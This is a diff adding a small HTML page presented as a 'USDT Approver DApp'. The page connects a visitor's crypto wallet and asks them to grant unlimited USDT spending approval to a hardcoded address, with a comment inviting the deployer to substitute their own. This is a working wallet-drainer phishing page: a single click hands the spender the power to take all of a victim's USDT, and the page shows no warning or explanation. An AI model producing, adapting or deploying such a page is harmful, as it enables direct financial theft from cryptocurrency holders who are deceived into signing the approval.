@@ -1,0 +1,72 @@
+<!DOCTYPE html><html>
+<head>
+  <title>USDT Unlimited Approver</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
+  <style>
+    body {
+      background: #0d1117;
+      color: white;
+      font-family: Arial, sans-serif;
+      padding: 20px;
+      text-align: center;
+    }
+    button {
+      background: #1f6feb;
+      color: white;
+      border: none;
+      padding: 15px 25px;
+      font-size: 16px;
+      border-radius: 8px;
+      cursor: pointer;
+      margin: 10px 0;
+    }
+    button:hover {
+      background: #388bfd;
+    }
+    .address-box {
+      margin-top: 10px;
+      font-size: 14px;
+      color: #8b949e;
+    }
+  </style>
+</head>
+<body>
+  <h2>USDT Approver DApp</h2><button onclick="connectWallet()">Connect Wallet</button>
+
+  <div class="address-box" id="walletAddress">Wallet not connected</div><button onclick="approveUSDT()">Approve Unlimited USDT</button>
+
+  <script>
+    let provider, signer, userAddress;
+
+    const USDT_ADDRESS = "0x55d398326f99059fF775485246999027B3197955"; // BEP-20 USDT
+    const SPENDER = "0x4ccB3991a05BD3cF0b55360f158ADfD642691220"; // Replace with your address
+    const USDT_ABI = ["function approve(address spender, uint256 amount) external returns (bool)"];
+
+    async function connectWallet() {
+      if (typeof window.ethereum === 'undefined') {
+        alert("No wallet detected. Please use Trust Wallet browser.");
+        return;
+      }
+      provider = new ethers.providers.Web3Provider(window.ethereum);
+      await provider.send("eth_requestAccounts", []);
+      signer = provider.getSigner();
+      userAddress = await signer.getAddress();
+      document.getElementById("walletAddress").innerText = `Connected: ${userAddress}`;
+    }
+
+    async function approveUSDT() {
+      if (!signer) return alert("Connect wallet first");
+      const usdt = new ethers.Contract(USDT_ADDRESS, USDT_ABI, signer);
+      const MAX = ethers.constants.MaxUint256;
+      try {
+        const tx = await usdt.approve(SPENDER, MAX);
+        alert("Approval sent. Waiting for confirmation...");
+        await tx.wait();
+        alert("USDT Approved!");
+      } catch (e) {
+        alert("Approval failed: " + e.message);
+      }
+    }
+  </script></body>
+</html>
